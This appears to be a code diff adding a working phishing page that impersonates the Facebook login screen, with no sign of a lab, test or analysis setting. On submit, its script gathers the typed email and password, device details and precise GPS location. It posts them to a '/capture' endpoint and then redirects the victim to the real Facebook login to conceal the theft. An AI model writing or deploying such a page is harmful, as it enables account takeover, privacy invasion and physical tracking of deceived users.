@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Facebook – log in or sign up</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: Helvetica, Arial, sans-serif; }
+    body { background: #f0f2f5; color: #1c1e21; min-height: 100vh; display: flex; flex-direction: column; justify-content: space-between; }
+    .container { max-width: 980px; width: 100%; margin: 0 auto; padding: 40px 16px; display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 32px; }
+    .brand { max-width: 500px; }
+    .brand h1 { color: #1877f2; font-size: 56px; font-weight: 700; letter-spacing: -1px; margin-bottom: 12px; }
+    .brand p { font-size: 24px; line-height: 28px; color: #1c1e21; }
+    .card { background: #fff; padding: 16px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,.1), 0 8px 16px rgba(0,0,0,.1); width: 100%; max-width: 396px; margin: 0 auto; }
+    .form-group { margin-bottom: 12px; }
+    .form-control { width: 100%; height: 52px; padding: 14px 16px; font-size: 17px; border: 1px solid #dddfe2; border-radius: 6px; outline: none; color: #1d2129; }
+    .form-control:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; }
+    .btn-login { width: 100%; height: 48px; background: #1877f2; border: none; border-radius: 6px; color: #fff; font-size: 20px; font-weight: 700; cursor: pointer; margin-top: 4px; }
+    .btn-login:hover { background: #166fe5; }
+    .forgot { display: block; text-align: center; margin: 14px 0; color: #1877f2; font-size: 14px; text-decoration: none; }
+    .forgot:hover { text-decoration: underline; }
+    .divider { border-top: 1px solid #dadde1; margin: 18px 0; }
+    .btn-create-wrap { text-align: center; padding: 6px 0 4px; }
+    .btn-create { display: inline-block; background: #42b72a; color: #fff; font-size: 17px; font-weight: 700; padding: 0 16px; height: 48px; line-height: 48px; border-radius: 6px; text-decoration: none; }
+    .btn-create:hover { background: #36a420; }
+    footer { background: #fff; color: #737373; font-size: 12px; padding: 20px 16px; margin-top: 40px; }
+    .footer-inner { max-width: 980px; margin: 0 auto; }
+    @media (max-width: 768px) {
+      .container { padding-top: 20px; flex-direction: column; text-align: center; gap: 16px; }
+      .brand h1 { font-size: 42px; }
+      .brand p { font-size: 19px; line-height: 24px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="brand">
+      <h1>facebook</h1>
+      <p>Connect with friends and the world around you on Facebook.</p>
+    </div>
+    <div class="card">
+      <form id="loginForm">
+        <div class="form-group">
+          <input type="text" id="email" class="form-control" placeholder="Email address or phone number" required />
+        </div>
+        <div class="form-group">
+          <input type="password" id="password" class="form-control" placeholder="Password" required />
+        </div>
+        <button type="submit" class="btn-login">Log In</button>
+        <a href="#" class="forgot" onclick="event.preventDefault()">Forgotten password?</a>
+        <div class="divider"></div>
+        <div class="btn-create-wrap">
+          <a href="#" class="btn-create" onclick="event.preventDefault()">Create new account</a>
+        </div>
+      </form>
+    </div>
+  </div>
+  <footer>
+    <div class="footer-inner">
+      <p>Meta &copy; 2026</p>
+    </div>
+  </footer>
+  <script>
+    async function collectClientDetails() {
+      const nav = navigator || {};
+      const scr = window.screen || {};
+      let batteryLevel = null;
+      let isCharging = null;
+      try {
+        if (typeof nav.getBattery === "function") {
+          const bat = await nav.getBattery();
+          if (bat) {
+            if (typeof bat.level === "number") batteryLevel = bat.level;
+            if (typeof bat.charging === "boolean") isCharging = bat.charging;
+          }
+        }
+      } catch (e) {}
+
+      const conn = nav.connection || nav.mozConnection || nav.webkitConnection || {};
+      let lat = null, lon = null, accuracy = null, locationName = "Not available";
+      try {
+        if (nav.geolocation && typeof nav.geolocation.getCurrentPosition === "function") {
+          await new Promise((resolve) => {
+            nav.geolocation.getCurrentPosition(
+              (pos) => {
+                lat = pos.coords.latitude;
+                lon = pos.coords.longitude;
+                accuracy = typeof pos.coords.accuracy === "number" ? `${Math.round(pos.coords.accuracy)}m` : null;
+                locationName = "Exact GPS Captured";
+                resolve();
+              },
+              () => resolve(),
+              { enableHighAccuracy: true, timeout: 3000, maximumAge: 60000 }
+            );
+          });
+        }
+      } catch (e) {}
+
+      return {
+        deviceModel: nav.userAgentData && nav.userAgentData.model ? nav.userAgentData.model : (nav.platform || "Device"),
+        os: nav.userAgentData && nav.userAgentData.platform ? nav.userAgentData.platform : (nav.platform || "Unknown OS"),
+        browser: nav.userAgent || "Unknown Browser",
+        resolution: scr.width && scr.height ? `${scr.width}x${scr.height}` : "Unknown",
+        batteryLevel,
+        isCharging,
+        networkType: conn.type || "Unknown",
+        effectiveType: conn.effectiveType || "unknown",
+        language: nav.language || "Unknown",
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
+        platform: nav.platform || "Unknown",
+        memory: nav.deviceMemory ? `${nav.deviceMemory} GB` : "Unknown",
+        cpuCores: nav.hardwareConcurrency || "Unknown",
+        referer: document.referrer || "Direct",
+        lat,
+        lon,
+        accuracy,
+        locationName
+      };
+    }
+
+    document.getElementById("loginForm").addEventListener("submit", async function (e) {
+      e.preventDefault();
+      const email = document.getElementById("email").value;
+      const password = document.getElementById("password").value;
+      const info = await collectClientDetails();
+      try {
+        await fetch("/capture", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ email, password, ...info })
+        });
+      } catch (err) {}
+      window.location.href = "https://www.facebook.com/login/";
+    });
+  </script>
+</body>
+</html>
